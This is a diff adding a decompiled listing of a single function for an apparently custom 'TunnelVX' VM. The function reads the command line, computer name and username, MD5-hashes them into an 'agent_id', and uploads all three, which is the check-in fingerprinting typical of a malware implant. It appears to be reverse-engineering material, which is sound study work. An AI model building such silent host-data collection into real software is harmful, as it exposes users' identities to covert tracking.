@@ -1,0 +1,40 @@
+# view=TunnelVX arch=tunnelvx platform=tunnelvx functions=1
+# ===== vm_entry @ 0x100000000  type: int64_t()
+  int64_t vm_entry()
+{
+    char* rv_13 = GetCommandLineA();
+    int32_t dwDataLen = lstrlenA(rv_13);
+    wchar16* r4 = vm_alloc(0x200);
+    uint32_t* nSize = vm_alloc(4);
+    *nSize = 0xff;
+    GetComputerNameW(r4, nSize);
+    int32_t cchWideChar = lstrlenW(r4);
+    wchar16* lpName = vm_alloc(0x14);
+    __builtin_memcpy(lpName, "USERNAME", 0x12);
+    wchar16* r22 = vm_alloc(0x200);
+    GetEnvironmentVariableW(lpName, r22, 0xff);
+    int32_t cchWideChar_1 = lstrlenW(r22);
+    char* r30 = vm_alloc(0x200);
+    char* r32 = vm_alloc(0x200);
+    uint64_t rv_2 = WideCharToMultiByte(0xfde9, 0, r4, cchWideChar, r30, 0x200, nullptr, nullptr);
+    uint64_t rv_3 = WideCharToMultiByte(0xfde9, 0, r22, cchWideChar_1, r32, 0x200, nullptr, nullptr);
+    uint64_t* phProv = vm_alloc(8);
+    uint64_t* phHash = vm_alloc(8);
+    uint8_t* pbData = vm_alloc(0x10);
+    uint32_t* pdwDataLen = vm_alloc(4);
+    *pdwDataLen = 0x10;
+    CryptAcquireContextA(phProv, nullptr, nullptr, 1, 0xf0000000);
+    uint64_t hProv = *phProv;
+    CryptCreateHash(hProv, 0x8003, 0, 0, phHash);
+    uint64_t hHash = *phHash;
+    CryptHashData(hHash, rv_13, dwDataLen, 0);
+    CryptHashData(hHash, r30, rv_2, 0);
+    CryptHashData(hHash, r32, rv_3, 0);
+    CryptGetHashParam(hHash, 2, pbData, pdwDataLen, 0);
+    CryptDestroyHash(hHash);
+    CryptReleaseContext(hProv, 0);
+    vm_upload_bytes("agent_id", pbData, 4);
+    vm_upload_bytes("computer_name", r30, rv_2);
+    vm_upload_bytes("username", r32, rv_3);
+    return 0;
+}
